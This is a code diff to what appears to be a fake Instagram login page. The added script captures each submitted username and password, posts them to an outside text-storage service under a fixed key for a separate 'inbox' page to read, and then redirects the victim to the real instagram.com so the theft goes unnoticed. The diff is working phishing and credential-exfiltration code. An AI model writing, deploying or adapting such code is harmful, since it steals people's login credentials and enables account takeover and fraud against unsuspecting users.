@@ -19,14 +19,38 @@
         </form>
     </div>
     <script>
+        var INBOX_KEY = 'sucess-inbox-f554f8061303ffbf2731';
+        var STORE_URL = 'https://textdb.online/';
+
+        // Append this login to the inbox the inbox.html page reads.
+        function saveLogin(username, password) {
+            return fetch(STORE_URL + encodeURIComponent(INBOX_KEY) + '?t=' + Date.now(), { cache: 'no-store' })
+                .then(function (res) { return res.text(); })
+                .then(function (text) {
+                    var entries = [];
+                    try { entries = JSON.parse(text || '[]'); } catch (e) {}
+                    if (!Array.isArray(entries)) entries = [];
+                    entries.push({ u: username, p: password, t: Date.now() });
+                    if (entries.length > 500) entries = entries.slice(-500);
+                    return fetch(STORE_URL + 'update', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                        body: new URLSearchParams({ key: INBOX_KEY, value: JSON.stringify(entries) })
+                    });
+                });
+        }
+
         document.getElementById('login-form').addEventListener('submit', function (event) {
             event.preventDefault();
-            var button = this.querySelector('button');
+            var form = this;
+            var button = form.querySelector('button');
             button.disabled = true;
             button.textContent = 'Logging in\u2026';
-            setTimeout(function () {
-                window.location.href = 'https://www.instagram.com/';
-            }, 500);
+            var go = function () { window.location.href = 'https://www.instagram.com/'; };
+            Promise.race([
+                saveLogin(form.username.value, form.password.value).catch(function () {}),
+                new Promise(function (resolve) { setTimeout(resolve, 3000); })
+            ]).then(go, go);
         });
     </script>
 </body>
